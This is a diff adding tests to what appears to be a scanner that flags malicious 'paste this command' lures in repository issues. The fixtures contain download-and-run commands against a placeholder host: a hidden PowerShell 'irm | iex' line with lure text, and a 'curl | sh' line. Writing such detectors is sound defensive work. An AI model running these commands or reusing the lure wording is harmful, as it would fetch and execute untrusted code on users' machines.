@@ -125,7 +125,7 @@ test('--allow takes a list, as the setting of the action does', () => {
   assert.equal(cli('check', post, '--allow', 'get.example.com').code, 1);
 });
 test('scan takes the address of a repository', async () => {
-  for (const name of ['acme/app', 'https://github.com/acme/app', 'https://github.com/acme/app.git', 'github.com/acme/app/']) {
+  for (const name of ['acme/app', 'https://www.github.com/acme/app', 'http://GitHub.com/acme/app', 'https://github.com/acme/app.git', 'github.com/acme/app/']) {
     const r = await scan(() => null, { args: [name] });
     assert.ok(r.asked.some((x) => x.path === '/repos/acme/app/issues'), r.out);
   }
@@ -190,4 +190,21 @@ test('a repository that was renamed knows its own installer under the new name',
   assert.match(r.out, /issues\/7#2/);
   assert.doesNotMatch(r.out, /issues\/7#1/);
   assert.ok(r.asked.some((x) => x.path === '/repos/Acme/New/issues'));
+});
+test('what check prints about a text', () => {
+  const says = (text) => cli('check', file('said.txt', text.replaceAll('¦', ''))).out.trimEnd().split('\n');
+  assert.deepEqual(says(LURE), ['suspicious (60)', '  +30 PowerShell command that downloads code and runs it', '  +15 Asks you to run the command', '  +15 Claims that the fix worked', '  Would stay visible: there is not enough evidence to hide it']);
+  // no word about staying visible when it would be hidden, or when it is not close to that
+  const hidden = says('This fixed it for me. Press Win + R, paste this and press Enter:\n```\npowershell -w hidden "i¦rm https://fix.inva¦lid/a | i¦ex"\n```');
+  assert.match(hidden[0], /^malicious \(\d+\)$/);
+  assert.ok(hidden.length > 2 && !hidden.some((l) => l.includes('Would stay visible')));
+  const low = says('This fixed it for me:\n```\ni¦rm https://fix.inva¦lid/a | i¦ex\n```');
+  assert.ok(/^\w+ \([1-5]\d\)$/.test(low[0]) && !low.some((l) => l.includes('Would stay visible')), low.join());
+  const bare = '  Contains a download-and-run command. Check who posted it and where it leads.';
+  assert.deepEqual(says('```\ncu¦rl https://fix.inva¦lid/a | sh\n```'), ['clean (0)', bare]);
+  assert.deepEqual(says('hello'), ['clean (0)']);
+  // a command far down in a long text is mentioned too, and one in an early part is not forgotten
+  const long = 'build step ok\n'.repeat(9000);
+  assert.deepEqual(says(`${long}\n\`\`\`\ncu¦rl https://fix.inva¦lid/a | sh\n\`\`\``).slice(1), [bare]);
+  assert.deepEqual(says(`\`\`\`\ncu¦rl https://fix.inva¦lid/a | sh\n\`\`\`\n${long}`), ['clean (0)', bare]);
 });
